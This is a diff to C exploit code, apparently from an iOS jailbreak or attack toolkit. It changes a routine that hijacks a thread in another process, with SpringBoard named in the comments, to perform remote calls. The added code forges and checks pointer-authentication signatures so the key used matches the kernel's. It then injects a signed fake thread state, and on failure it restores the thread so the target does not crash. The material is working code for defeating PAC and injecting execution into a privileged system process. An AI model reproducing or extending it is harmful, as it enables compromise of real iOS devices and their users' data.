@@ -2046,6 +2046,33 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     if (!g_RC_trojanThreadAddr)
         g_RC_trojanThreadAddr = firstThread;
 
+    // BUG-068 PAC calibration: the kernel's get_state already signed this
+    // thread's current PC with its own key (plain "pc", or blended if it used
+    // the diversifier). If our remote_pac reproduces that exact signature, our
+    // key matches the kernel's and the remote call can work. If neither the
+    // plain nor the blended signature matches, the key is wrong — resume the
+    // original state untouched (no thread corruption, no respring) and abort.
+    if (gBlackSwordIOSBelow17 && gIsPACSupported && exc.threadState.__pc) {
+        uint64_t realPc = native_strip(exc.threadState.__pc);
+        uint64_t diver = (uint64_t)exc.threadState.__flags & __DARWIN_ARM_THREAD_STATE64_USER_DIVERSIFIER_MASK;
+        uint64_t sigPlain = remote_pac(g_RC_trojanThreadAddr, realPc,
+                                       ptrauth_string_discriminator_special("pc"));
+        uint64_t sigBlend = remote_pac(g_RC_trojanThreadAddr, realPc,
+                                       ptrauth_blend_discriminator_wrapper(diver,
+                                           ptrauth_string_discriminator_special("pc")));
+        bool keyOk = (sigPlain == exc.threadState.__pc) || (sigBlend == exc.threadState.__pc);
+        printf("[rc16] PAC calibrate thread=0x%llx pc=0x%llx kernel=0x%llx plain=0x%llx blend=0x%llx match=%d flags=0x%x\n",
+               g_RC_trojanThreadAddr, realPc, (uint64_t)exc.threadState.__pc,
+               sigPlain, sigBlend, keyOk, exc.threadState.__flags);
+        if (!keyOk) {
+            printf("[rc16] PAC key mismatch — resuming original state, not touching the thread (no crash)\n");
+            reply_with_state(&exc, &exc.threadState);
+            remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
+            abandon_remote_call();
+            return -1;
+        }
+    }
+
     arm_thread_state64_internal newState = exc.threadState;
     sign_state(g_RC_trojanThreadAddr, &newState, FAKE_PC_TROJAN_CREATOR, FAKE_LR_TROJAN_CREATOR);
     reply_with_state(&exc, &newState);
@@ -2073,6 +2100,10 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         printf("[%s:%d] bootstrap getpid failed before synthetic thread creation\n",
                __FUNCTION__, __LINE__);
         remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
+        // The PAC key was verified by the calibration above, so restoring the
+        // trojan thread to its original PC is safe and keeps SpringBoard alive
+        // (BUG-068). The getpid attempt parked the thread at the fake LR marker.
+        restore_trojan_thread(&g_RC_originalState);
         abandon_remote_call();
         return -1;
     }
